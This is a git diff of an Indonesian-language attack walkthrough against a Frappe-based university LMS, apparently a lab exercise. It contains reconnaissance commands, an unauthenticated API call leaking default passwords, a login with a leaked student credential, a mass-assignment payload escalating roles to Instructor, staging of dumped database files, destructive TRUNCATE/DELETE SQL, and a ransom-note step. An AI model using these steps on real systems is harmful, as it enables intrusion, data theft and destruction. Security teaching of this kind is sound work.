@@ -12,42 +12,42 @@ Pemindaian layanan publik, identifikasi teknologi Frappe/Jinja2, enumerasi direk
 ### Langkah 01 — Port Scanning (Nmap)
 - **Tujuan:** Memindai port terbuka dan versi layanan pada server target LMS
 ```text
-nmap -sV -sC 192.168.43.159
+nmap -sV -sC 10.10.206.21
 ```
 ![Bukti Langkah 01](assets/results/s01-attack-1.png)
 
 ### Langkah 02 — Technology Fingerprinting (WhatWeb)
 - **Tujuan:** Mengidentifikasi teknologi web server, framework, dan header aplikasi
 ```text
-whatweb -v http://192.168.43.159
+whatweb -v http://10.10.206.21
 ```
 ![Bukti Langkah 02](assets/results/s02-attack-1.png)
 
 ### Langkah 03 — Web Vulnerability Scanning (Nikto)
 - **Tujuan:** Memindai kerentanan web, misconfig, dan file sensitif pada server
 ```text
-nikto -h http://192.168.43.159
+nikto -h http://10.10.206.21
 ```
 ![Bukti Langkah 03](assets/results/s03-attack-1.png)
 
 ### Langkah 04 — Directory Brute-Force (Gobuster)
 - **Tujuan:** Menemukan direktori dan path tersembunyi pada web LMS
 ```text
-gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt
+gobuster dir -u http://10.10.206.21 -w /usr/share/wordlists/dirb/common.txt
 ```
 ![Bukti Langkah 04](assets/results/s04-attack-1.png)
 
 ### Langkah 05 — API Endpoint Enumeration (ffuf)
 - **Tujuan:** Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses
 ```text
-ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt
+ffuf -u http://10.10.206.21/api/method/lms.lms.api.FUZZ -w lms_methods.txt
 ```
 ![Bukti Langkah 05](assets/results/s05-attack-1.png)
 
 ### Langkah 06 — Information Disclosure (Kebocoran Endpoint API LMS)
 - **Tujuan:** Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200)
 ```text
-curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings
+curl -s http://10.10.206.21/api/method/lms.lms.api.get_lms_settings
 ```
 ![Bukti Langkah 06](assets/results/s06-attack-1.png)
 
@@ -57,7 +57,7 @@ Pemanfaatan format akun mahasiswa dan default password yang bocor pada Fase 1 un
 ### Langkah 07 — Initial Access - Login Akun Mahasiswa (Kredensial Bocor)
 - **Tujuan:** Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1
 ```text
-POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)
+POST http://10.10.206.21/api/method/login (adi.fajarwati220696@student.univ-xyz.ac.id / Mahasiswa123!)
 ```
 ![Bukti Langkah 07](assets/results/s07-attack-1.png)
 ![Bukti Langkah 07](assets/results/s07-attack-2.png)
@@ -68,7 +68,7 @@ Penyalahgunaan kelemahan Mass Assignment pada endpoint update_profile_settings d
 ### Langkah 08 — Broken Access Control / BAC (Mass Assignment & Role Escalation)
 - **Tujuan:** Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285)
 ```text
-fetch("http://192.168.43.159/api/method/lms.lms.api.update_profile_settings", {method:"POST", body:'{"settings":"{\"roles\":[\"Instructor\"]}"}'})
+fetch("http://10.10.206.21/api/method/lms.lms.api.update_profile_settings", {method:"POST", body:'{"settings":"{\"roles\":[\"Instructor\"]}"}'})
 ```
 ![Bukti Langkah 08](assets/results/s08-attack-1.png)
 ![Bukti Langkah 08](assets/results/s08-attack-2.png)
@@ -139,7 +139,7 @@ Pengarsipan hasil dump di /tmp, enkripsi arsip dengan OpenSSL AES-256, eksfiltra
 ### Langkah 16 — Data Staging & Archiving di /tmp
 - **Tujuan:** Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi & dieksfiltrasi
 ```text
-tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv
+tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv loot_dosen.csv
 ```
 ![Bukti Langkah 16](assets/results/s16-attack-1.png)
 
@@ -165,7 +165,7 @@ TRUNCATE mahasiswa, nilai_akademik, dosen CASCADE; / DELETE FROM tabUser WHERE n
 ![Bukti Langkah 19](assets/results/s19-attack-1.png)
 
 ### Langkah 20 — Pembuatan Ransom Note (RANSOM_NOTE.txt)
-- **Tujuan:** Meninggalkan pesan tebusan ransomware di server target
+- **Tujuan:** Meninggalkan pesan tebusan RANSOM_NOTE.txt pada direktori situs lms.localhost / /tmp
 ```text
 cat > /tmp/RANSOM_NOTE.txt <<'EOF' ... YOUR DATA HAS BEEN ENCRYPTED ... EOF
 ```
